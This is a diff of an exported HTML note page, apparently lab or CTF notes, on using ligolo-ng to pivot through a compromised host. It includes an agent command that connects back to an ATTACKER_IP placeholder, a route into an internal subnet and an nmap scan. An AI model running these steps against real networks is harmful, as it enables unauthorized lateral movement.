@@ -3,7 +3,7 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-08-07 Fri 15:48 -->
+<!-- 2026-12-01 Tue 21:32 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>ligolo-ng</title>
@@ -868,18 +868,18 @@ pre {
 <h2>Table of Contents</h2>
 <div id="text-table-of-contents" role="doc-toc">
 <ul>
-<li><a href="#org52adb62">Installation</a></li>
-<li><a href="#org4dc6f2c">Core Concepts</a></li>
-<li><a href="#org582ad51">Common Workflows</a>
+<li><a href="#org9095e32">Installation</a></li>
+<li><a href="#orgb0da006">Core Concepts</a></li>
+<li><a href="#org31bd011">Common Workflows</a>
 <ul>
-<li><a href="#org42bbe07">One-time setup — create the tun interface</a></li>
-<li><a href="#org09a72f0">Start the proxy (attack machine)</a></li>
-<li><a href="#org200dcd0">Deploy and run the agent (target)</a></li>
-<li><a href="#org850722b">Start the tunnel and add the route</a></li>
-<li><a href="#org9ebb88a">Verify connectivity</a></li>
+<li><a href="#org27fe8b8">One-time setup — create the tun interface</a></li>
+<li><a href="#org6471d34">Start the proxy (attack machine)</a></li>
+<li><a href="#orgcb7f5f9">Deploy and run the agent (target)</a></li>
+<li><a href="#org464d1a4">Start the tunnel and add the route</a></li>
+<li><a href="#org57d18e5">Verify connectivity</a></li>
 </ul>
 </li>
-<li><a href="#orgc1370c3">Tips</a></li>
+<li><a href="#org1d0f6e4">Tips</a></li>
 </ul>
 </div>
 </div>
@@ -899,29 +899,29 @@ Related: <a href="pentest/20260711T205041--dead-drop__ad_ctf_redo_web.html">Dead
          <a href="20260213T071359--bloodhound__cybersecurity_tool.html">BloodHound</a>
          <a href="20260314T005731--mimikatz__cybersecurity_tool.html">Mimikatz</a>
 </p>
-<div id="outline-container-org52adb62" class="outline-2">
-<h2 id="org52adb62">Installation</h2>
-<div class="outline-text-2" id="text-org52adb62">
+<div id="outline-container-org9095e32" class="outline-2">
+<h2 id="org9095e32">Installation</h2>
+<div class="outline-text-2" id="text-org9095e32">
 <p>
 Not packaged for apt on Parrot/Kali — download the release binary
 directly.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_0be1e5ce12f947e7b7bfbd4e7515c8e8>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_e05c926b8992425380b9ffb4675f91e0>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_0be1e5ce12f947e7b7bfbd4e7515c8e8=document.querySelector('button[name=btn_0be1e5ce12f947e7b7bfbd4e7515c8e8]');
-copyBtnbtn_0be1e5ce12f947e7b7bfbd4e7515c8e8.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`wget https://github.com/nicocha30/ligolo-ng/releases/latest/download/ligolo-ng_proxy_<version>_linux_amd64.tar.gz\ntar xzf ligolo-ng_proxy_*.tar.gz\n\nwget https://github.com/nicocha30/ligolo-ng/releases/latest/download/ligolo-ng_agent_<version>_linux_amd64.tar.gz\ntar xzf ligolo-ng_agent_*.tar.gz\n`);copyBtnbtn_0be1e5ce12f947e7b7bfbd4e7515c8e8.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_0be1e5ce12f947e7b7bfbd4e7515c8e8.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_e05c926b8992425380b9ffb4675f91e0=document.querySelector('button[name=btn_e05c926b8992425380b9ffb4675f91e0]');
+copyBtnbtn_e05c926b8992425380b9ffb4675f91e0.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`wget https://github.com/nicocha30/ligolo-ng/releases/latest/download/ligolo-ng_proxy_<version>_linux_amd64.tar.gz\ntar xzf ligolo-ng_proxy_*.tar.gz\n\nwget https://github.com/nicocha30/ligolo-ng/releases/latest/download/ligolo-ng_agent_<version>_linux_amd64.tar.gz\ntar xzf ligolo-ng_agent_*.tar.gz\n`);copyBtnbtn_e05c926b8992425380b9ffb4675f91e0.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_e05c926b8992425380b9ffb4675f91e0.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">wget https://github.com/nicocha30/ligolo-ng/releases/latest/download/ligolo-ng_proxy_&lt;version&gt;_linux_amd64.tar.gz
+<pre class="src src-shell"><code>wget https://github.com/nicocha30/ligolo-ng/releases/latest/download/ligolo-ng_proxy_&lt;version&gt;_linux_amd64.tar.gz
 tar xzf ligolo-ng_proxy_*.tar.gz
 
 wget https://github.com/nicocha30/ligolo-ng/releases/latest/download/ligolo-ng_agent_&lt;version&gt;_linux_amd64.tar.gz
 tar xzf ligolo-ng_agent_*.tar.gz
-</pre>
+</code></pre>
 </div></div>
 
 <p>
@@ -931,9 +931,9 @@ connection issues.
 </p>
 </div>
 </div>
-<div id="outline-container-org4dc6f2c" class="outline-2">
-<h2 id="org4dc6f2c">Core Concepts</h2>
-<div class="outline-text-2" id="text-org4dc6f2c">
+<div id="outline-container-orgb0da006" class="outline-2">
+<h2 id="orgb0da006">Core Concepts</h2>
+<div class="outline-text-2" id="text-orgb0da006">
 <table border="2" cellspacing="0" cellpadding="6" rules="groups" frame="hsides">
 
 
@@ -973,42 +973,42 @@ connection issues.
 </table>
 </div>
 </div>
-<div id="outline-container-org582ad51" class="outline-2">
-<h2 id="org582ad51">Common Workflows</h2>
-<div class="outline-text-2" id="text-org582ad51">
+<div id="outline-container-org31bd011" class="outline-2">
+<h2 id="org31bd011">Common Workflows</h2>
+<div class="outline-text-2" id="text-org31bd011">
 </div>
-<div id="outline-container-org42bbe07" class="outline-3">
-<h3 id="org42bbe07">One-time setup — create the tun interface</h3>
-<div class="outline-text-3" id="text-org42bbe07">
+<div id="outline-container-org27fe8b8" class="outline-3">
+<h3 id="org27fe8b8">One-time setup — create the tun interface</h3>
+<div class="outline-text-3" id="text-org27fe8b8">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_0c9c9913ba9d48bebc97316e7f9f067d>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_dc20f7b648fe44899f0519135f4f2aee>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_0c9c9913ba9d48bebc97316e7f9f067d=document.querySelector('button[name=btn_0c9c9913ba9d48bebc97316e7f9f067d]');
-copyBtnbtn_0c9c9913ba9d48bebc97316e7f9f067d.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`sudo ip tuntap add user $(whoami) mode tun ligolo\nsudo ip link set ligolo up\n`);copyBtnbtn_0c9c9913ba9d48bebc97316e7f9f067d.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_0c9c9913ba9d48bebc97316e7f9f067d.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_dc20f7b648fe44899f0519135f4f2aee=document.querySelector('button[name=btn_dc20f7b648fe44899f0519135f4f2aee]');
+copyBtnbtn_dc20f7b648fe44899f0519135f4f2aee.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`sudo ip tuntap add user $(whoami) mode tun ligolo\nsudo ip link set ligolo up\n`);copyBtnbtn_dc20f7b648fe44899f0519135f4f2aee.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_dc20f7b648fe44899f0519135f4f2aee.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">sudo ip tuntap add user $(whoami) mode tun ligolo
+<pre class="src src-shell"><code>sudo ip tuntap add user $(whoami) mode tun ligolo
 sudo ip link set ligolo up
-</pre>
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org09a72f0" class="outline-3">
-<h3 id="org09a72f0">Start the proxy (attack machine)</h3>
-<div class="outline-text-3" id="text-org09a72f0">
+<div id="outline-container-org6471d34" class="outline-3">
+<h3 id="org6471d34">Start the proxy (attack machine)</h3>
+<div class="outline-text-3" id="text-org6471d34">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_bb7a0952ffb8451aa648de3f59da9846>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_7e18a7902dec4b16af9ac24bcfc68e00>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_bb7a0952ffb8451aa648de3f59da9846=document.querySelector('button[name=btn_bb7a0952ffb8451aa648de3f59da9846]');
-copyBtnbtn_bb7a0952ffb8451aa648de3f59da9846.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`sudo ./proxy -selfcert\n`);copyBtnbtn_bb7a0952ffb8451aa648de3f59da9846.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_bb7a0952ffb8451aa648de3f59da9846.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_7e18a7902dec4b16af9ac24bcfc68e00=document.querySelector('button[name=btn_7e18a7902dec4b16af9ac24bcfc68e00]');
+copyBtnbtn_7e18a7902dec4b16af9ac24bcfc68e00.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`sudo ./proxy -selfcert\n`);copyBtnbtn_7e18a7902dec4b16af9ac24bcfc68e00.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_7e18a7902dec4b16af9ac24bcfc68e00.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">sudo ./proxy -selfcert
-</pre>
+<pre class="src src-shell"><code>sudo ./proxy -selfcert
+</code></pre>
 </div></div>
 
 <p>
@@ -1018,25 +1018,25 @@ handling.
 </p>
 </div>
 </div>
-<div id="outline-container-org200dcd0" class="outline-3">
-<h3 id="org200dcd0">Deploy and run the agent (target)</h3>
-<div class="outline-text-3" id="text-org200dcd0">
+<div id="outline-container-orgcb7f5f9" class="outline-3">
+<h3 id="orgcb7f5f9">Deploy and run the agent (target)</h3>
+<div class="outline-text-3" id="text-orgcb7f5f9">
 <p>
 Transfer the agent binary to the compromised host (scp, upload
 via webshell, etc.), then run:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_f80e7e8f13fa46ada3786e980da6725a>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_3a50bb612f904a8bae948ae8e5fc4b14>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_f80e7e8f13fa46ada3786e980da6725a=document.querySelector('button[name=btn_f80e7e8f13fa46ada3786e980da6725a]');
-copyBtnbtn_f80e7e8f13fa46ada3786e980da6725a.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`./agent -connect <ATTACKER_IP>:11601 -ignore-cert\n`);copyBtnbtn_f80e7e8f13fa46ada3786e980da6725a.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_f80e7e8f13fa46ada3786e980da6725a.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_3a50bb612f904a8bae948ae8e5fc4b14=document.querySelector('button[name=btn_3a50bb612f904a8bae948ae8e5fc4b14]');
+copyBtnbtn_3a50bb612f904a8bae948ae8e5fc4b14.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`./agent -connect <ATTACKER_IP>:11601 -ignore-cert\n`);copyBtnbtn_3a50bb612f904a8bae948ae8e5fc4b14.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_3a50bb612f904a8bae948ae8e5fc4b14.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">./agent -connect &lt;ATTACKER_IP&gt;:11601 -ignore-cert
-</pre>
+<pre class="src src-shell"><code>./agent -connect &lt;ATTACKER_IP&gt;:11601 -ignore-cert
+</code></pre>
 </div></div>
 
 <p>
@@ -1044,26 +1044,26 @@ Default listener port on the proxy side is 11601.
 </p>
 </div>
 </div>
-<div id="outline-container-org850722b" class="outline-3">
-<h3 id="org850722b">Start the tunnel and add the route</h3>
-<div class="outline-text-3" id="text-org850722b">
+<div id="outline-container-org464d1a4" class="outline-3">
+<h3 id="org464d1a4">Start the tunnel and add the route</h3>
+<div class="outline-text-3" id="text-org464d1a4">
 <p>
 In the ligolo proxy interface, once the agent has connected:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>TEXT</span><button class='copyBtn' name=btn_fe236d8dacf14bf0936855e3a1aa08a5>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>TEXT</span><button class='copyBtn' name=btn_5ed4b0c82b2e48268525a9711aef8e5e>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_fe236d8dacf14bf0936855e3a1aa08a5=document.querySelector('button[name=btn_fe236d8dacf14bf0936855e3a1aa08a5]');
-copyBtnbtn_fe236d8dacf14bf0936855e3a1aa08a5.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`session\nifconfig\nstart\n`);copyBtnbtn_fe236d8dacf14bf0936855e3a1aa08a5.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_fe236d8dacf14bf0936855e3a1aa08a5.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_5ed4b0c82b2e48268525a9711aef8e5e=document.querySelector('button[name=btn_5ed4b0c82b2e48268525a9711aef8e5e]');
+copyBtnbtn_5ed4b0c82b2e48268525a9711aef8e5e.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`session\nifconfig\nstart\n`);copyBtnbtn_5ed4b0c82b2e48268525a9711aef8e5e.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_5ed4b0c82b2e48268525a9711aef8e5e.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-text">session
+<pre class="src src-text"><code>session
 ifconfig
 start
-</pre>
+</code></pre>
 </div></div>
 
 <p>
@@ -1077,34 +1077,34 @@ the internal subnet via the <code>ligolo</code> interface:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_c4777c84b2674ec2a8ce12cb748bb17f>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_5d72a2853596486b9ed029bd6d600abd>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_c4777c84b2674ec2a8ce12cb748bb17f=document.querySelector('button[name=btn_c4777c84b2674ec2a8ce12cb748bb17f]');
-copyBtnbtn_c4777c84b2674ec2a8ce12cb748bb17f.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`sudo ip route add 192.168.11.0/24 dev ligolo\n`);copyBtnbtn_c4777c84b2674ec2a8ce12cb748bb17f.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_c4777c84b2674ec2a8ce12cb748bb17f.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_5d72a2853596486b9ed029bd6d600abd=document.querySelector('button[name=btn_5d72a2853596486b9ed029bd6d600abd]');
+copyBtnbtn_5d72a2853596486b9ed029bd6d600abd.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`sudo ip route add 192.168.11.0/24 dev ligolo\n`);copyBtnbtn_5d72a2853596486b9ed029bd6d600abd.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_5d72a2853596486b9ed029bd6d600abd.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">sudo ip route add 192.168.11.0/24 dev ligolo
-</pre>
+<pre class="src src-shell"><code>sudo ip route add 192.168.11.0/24 dev ligolo
+</code></pre>
 </div></div>
 </div>
 </div>
-<div id="outline-container-org9ebb88a" class="outline-3">
-<h3 id="org9ebb88a">Verify connectivity</h3>
-<div class="outline-text-3" id="text-org9ebb88a">
+<div id="outline-container-org57d18e5" class="outline-3">
+<h3 id="org57d18e5">Verify connectivity</h3>
+<div class="outline-text-3" id="text-org57d18e5">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_28cfee74b4794ec8bb79253cd89af00e>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_d80ce1f1f2054183bbc5f5268903fd4d>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_28cfee74b4794ec8bb79253cd89af00e=document.querySelector('button[name=btn_28cfee74b4794ec8bb79253cd89af00e]');
-copyBtnbtn_28cfee74b4794ec8bb79253cd89af00e.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`ip route | grep ligolo\nnmap -sT -Pn -p 445,3389,88 192.168.11.0/24\n`);copyBtnbtn_28cfee74b4794ec8bb79253cd89af00e.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_28cfee74b4794ec8bb79253cd89af00e.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_d80ce1f1f2054183bbc5f5268903fd4d=document.querySelector('button[name=btn_d80ce1f1f2054183bbc5f5268903fd4d]');
+copyBtnbtn_d80ce1f1f2054183bbc5f5268903fd4d.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`ip route | grep ligolo\nnmap -sT -Pn -p 445,3389,88 192.168.11.0/24\n`);copyBtnbtn_d80ce1f1f2054183bbc5f5268903fd4d.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_d80ce1f1f2054183bbc5f5268903fd4d.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
-<pre class="src src-shell">ip route | grep ligolo
+<pre class="src src-shell"><code>ip route | grep ligolo
 nmap -sT -Pn -p 445,3389,88 192.168.11.0/24
-</pre>
+</code></pre>
 </div></div>
 
 <p>
@@ -1115,9 +1115,9 @@ mean the route is broken. Confirm with a TCP-based check instead
 </div>
 </div>
 </div>
-<div id="outline-container-orgc1370c3" class="outline-2">
-<h2 id="orgc1370c3">Tips</h2>
-<div class="outline-text-2" id="text-orgc1370c3">
+<div id="outline-container-org1d0f6e4" class="outline-2">
+<h2 id="org1d0f6e4">Tips</h2>
+<div class="outline-text-2" id="text-org1d0f6e4">
 <ul class="org-ul">
 <li>Create the <code>tun</code> interface once per attack-machine boot, before
 starting the proxy — <code>start</code> inside the session will fail if the
